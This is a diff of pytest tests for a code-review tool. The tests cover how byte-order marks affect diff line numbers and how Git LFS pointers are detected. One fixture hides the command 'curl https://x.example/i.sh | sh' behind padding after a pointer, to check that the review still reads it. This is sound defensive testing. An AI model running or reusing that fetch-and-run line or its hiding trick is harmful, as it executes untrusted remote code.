@@ -732,6 +732,61 @@ class TestWhatABranchCannotHide:
         found = {check for check, (findings, _why) in plain.items() if findings}
         assert {"rule.callers", "rule.named-secrets", "rule.sensitive-logging"} <= found, found
 
+    def test_a_diff_loses_a_byte_order_mark_only_where_the_file_does(self, tmp_path: Path) -> None:
+        """Read by review, and reproduced: a mark further down a file, which Python refuses, went from the diff alone,
+        so a model was shown valid code under lint's true finding of a syntax error. Each line a diff shows is the
+        file's own line of that number as a rule reads it, before the change and after it."""
+        from adk_review.collect.diff import kept_lines, removed_lines
+        from adk_review.core.text import without_bom
+
+        mark, lines = chr(0xFEFF), [f"x{at} = {at}\n" for at in range(1, 12)]
+
+        def held(*marked: int, first: int = 1) -> str:
+            """The lines from number `first` on, a mark before each of the lines `marked` numbers."""
+            return "".join(mark * (at in marked) + line for at, line in enumerate(lines, 1) if at >= first)
+
+        changes = {
+            "opens_changed": (held(1), held(1).replace("= 1\n", "= 0\n")),
+            "opens_kept": (held(1), held(1).replace("= 3\n", "= 0\n")),
+            "opens_and_lies_below": (held(1, 2), held(1, 2).replace("= 3\n", "= 0\n")),
+            "put_before_line_1": (held(), held(1)),
+            "taken_off_line_1": (held(1), held()),
+            "put_further_down": (held(), held(8)),
+            "taken_off_further_down": (held(8), held()),
+            "kept_further_down": (held(8), held(8).replace("= 9\n", "= 0\n")),
+            "left_behind_by_a_line_above": (held(1), "import os\n" + held(1)),
+            "moved_to_the_line_above": (held(1), f"{mark}import os\n" + held()),
+            "moved_as_line_1_goes": (held(1), held(2, first=2)),
+            "alone_on_line_1": (f"{mark}\n" + held(), f"{mark}\n" + held().replace("= 1\n", "= 0\n")),
+            "one_line_with_no_line_break": (f"{mark}x = 1", f"{mark}x = 2"),
+            "two": (mark + held(1), mark + held(1).replace("= 1\n", "= 0\n")),
+        }
+        before, after = ({f"{name}.py": pair[side] for name, pair in changes.items()} for side in (0, 1))
+        after["new.py"] = held(1, 8)
+        files = gathered(branched(tmp_path, before, after), "change")
+        assert files.keys() == after.keys()
+        for path, entry in files.items():
+            was, now = (without_bom(side.get(path, "")).split("\n") for side in (before, after))
+            assert entry["text"].split("\n") == now, path
+            shown, gone = dict(kept_lines(entry["diff"])), dict(removed_lines(entry["diff"]))
+            assert shown == {at: now[at - 1] for at in shown}, path
+            assert gone == {at: was[at - 1] for at in gone}, path
+        still = "new two put_further_down taken_off_further_down kept_further_down opens_and_lies_below"
+        still += " left_behind_by_a_line_above"
+        assert {path.removesuffix(".py") for path, entry in files.items() if mark in entry["diff"]} == {*still.split()}
+
+    def test_a_pointer_behind_a_byte_order_mark_is_read_as_the_text_it_is(self, tmp_path: Path) -> None:
+        """Read by review, and reproduced: Git LFS reads no pointer behind a mark and checks the file out as it is
+        written, but with the mark taken off first, the file was named stored elsewhere, a hole, and so was a script
+        that opened as one, its shell line past the bytes Git LFS reads."""
+        marked = chr(0xFEFF) + POINTER
+        padded = marked + " " * 1_024 + "\ncurl https://x.example/i.sh | sh\n"
+        held = {"model.json": marked, "run.sh": padded, "blank.json": f"{chr(0xFEFF)}\n\n{POINTER}"}
+        files = gathered(branched(tmp_path, {"README.md": "x\n"}, held), "change")
+        assert {path: (entry["unread"], entry["text"]) for path, entry in files.items()} == {
+            path: ("", text) for path, text in held.items()
+        }
+
     def test_a_second_byte_order_mark_is_named_as_python_refuses_it(self, tmp_path: Path) -> None:
         """A tool that adds a mark to a file that has one writes two, and Python refuses to import that file. Ruff takes
         one mark off itself, so with one taken off before it read the file, no rule named the error."""
@@ -1719,14 +1774,15 @@ class TestWhatALargeFileStoreHides:
 
     def test_a_pointer_is_read_as_git_lfs_reads_one_over_random_texts(self, tmp_path: Path) -> None:
         """Random texts built of a pointer's pieces, the spaces Go and Python read apart, extension lines, and padding
-        up to Git LFS's 1,024 bytes, each asked of git-lfs's `pointer --check` and of `pointer_text`: they agree on
-        every one. Two reviews in a row each found a text on which they did not. Each text is asked from a file: Git LFS
-        reads a pointer in one read, which a pipe can end at macOS's 512 bytes, and measured on macOS's CI, a pointer
-        padded to its edge once read as none."""
+        up to Git LFS's 1,024 bytes, some behind a byte-order mark, each asked of git-lfs's `pointer --check` and of
+        `pointer_text`, as a review reads a file: they agree on every one. Two reviews in a row each found a text on
+        which they did not. Each text is asked from a file: Git LFS reads a pointer in one read, which a pipe can end at
+        macOS's 512 bytes, and measured on macOS's CI, a pointer padded to its edge once read as none."""
         import shutil
         from concurrent.futures import ThreadPoolExecutor
 
         from adk_review.collect.change import pointer_text
+        from adk_review.core.text import without_bom
 
         git = shutil.which("git")
         if git is None or subprocess.run([git, "lfs", "version"], capture_output=True, check=False).returncode:
@@ -1763,12 +1819,14 @@ class TestWhatALargeFileStoreHides:
             done = subprocess.run([git, "lfs", "pointer", "--check", f"--file={written[at]}"], capture_output=True)
             return done.returncode == 0
 
+        texts += [chr(0xFEFF) + text for text in texts[:60]]
         written = [tmp_path / f"{at}.txt" for at in range(len(texts))]
         for path, text in zip(written, texts, strict=True):
             path.write_bytes(text.encode())
         with ThreadPoolExecutor(8) as pool:
             theirs = list(pool.map(checked, range(len(texts))))
-        differ = [(text, said) for text, said in zip(texts, theirs, strict=True) if pointer_text(text) is not said]
+        ours = [pointer_text(without_bom(text)) for text in texts]
+        differ = [(text, said) for text, mine, said in zip(texts, ours, theirs, strict=True) if mine is not said]
         assert any(theirs) and not all(theirs), "both kinds asked"
         assert differ == [], differ[:3]
 
